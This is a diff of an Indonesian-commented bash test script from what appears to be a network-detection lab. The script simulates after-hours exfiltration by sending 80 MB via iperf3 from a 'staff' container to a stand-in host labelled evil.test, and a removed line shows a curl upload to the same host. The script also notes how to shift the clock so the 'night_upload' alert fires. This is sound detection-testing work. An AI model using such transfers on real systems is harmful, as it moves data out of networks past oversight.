@@ -1,15 +1,29 @@
 #!/usr/bin/env bash
 # Kartu: Night upload — kirim file besar keluar di luar jam kerja.
-# Owner: M6. Lengkapi IP tujuan + ukuran file sesuai lab.
+#
+# Detektor hanya menembak bila jam lokal (default Asia/Jakarta) di luar 06:00-22:00,
+# DAN orig_bytes >= max(20 MB, 3 x p95) untuk pasangan (src, dst, port) itu.
+# Karena itu ukuran default 80 MB: cukup di atas ambang 20 MB, dan jauh di atas
+# baseline iperf normal. Jalankan kartu ini pada jam yang benar, bukan siang hari.
+#
+# Di dalam lab, `ext` (203.0.113.81) menjalankan `iperf3 -s -p 5201`.
 set -euo pipefail
 
-TARGET_IP="${TARGET_IP:-203.0.113.9}"   # IP "Internet" di lab
+TARGET_IP="${TARGET_IP:-203.0.113.81}"   # ext (evil.test) di zona internet
+TARGET_PORT="${TARGET_PORT:-5201}"
 SIZE_MB="${SIZE_MB:-80}"
+CONTAINER="${CONTAINER:-staff}"
 
-echo "[night_upload] mengirim ${SIZE_MB} MB ke ${TARGET_IP} ..."
-# Contoh dengan iperf3 (server harus jalan di TARGET_IP):
-#   iperf3 -c "$TARGET_IP" -t 30 -n "${SIZE_MB}M"
-# Alternatif scp / curl -T:
-#   dd if=/dev/urandom of=/tmp/blob bs=1M count="$SIZE_MB"
-#   curl -T /tmp/blob "http://${TARGET_IP}/upload"
-echo "TODO(M6): isi perintah di atas, lalu cek alert night_upload muncul."
+hour=$(date +%H)
+if [ "$hour" -ge 6 ] && [ "$hour" -lt 22 ]; then
+  echo "[night_upload] PERINGATAN: sekarang jam $hour, di dalam jam kerja (06-22)." >&2
+  echo "[night_upload] Detektor night_upload sengaja tidak menembak di jam kerja." >&2
+  echo "[night_upload] Untuk uji cepat, set jam container ke luar jam kerja:" >&2
+  echo "               docker exec -u 0 $CONTAINER date -s '2026-12-17 02:00:00'" >&2
+fi
+
+echo "[night_upload] mengirim ${SIZE_MB} MB dari $CONTAINER ke ${TARGET_IP}:${TARGET_PORT}"
+docker exec "$CONTAINER" iperf3 -c "$TARGET_IP" -p "$TARGET_PORT" -n "${SIZE_MB}M"
+
+echo "[night_upload] selesai; tunggu 1-2 siklus engine (10 s), lalu cek:"
+echo "               docker exec engine python3 -c \"import json;[print(json.loads(l)['rule']) for l in open('/data/alerts.jsonl')]\""
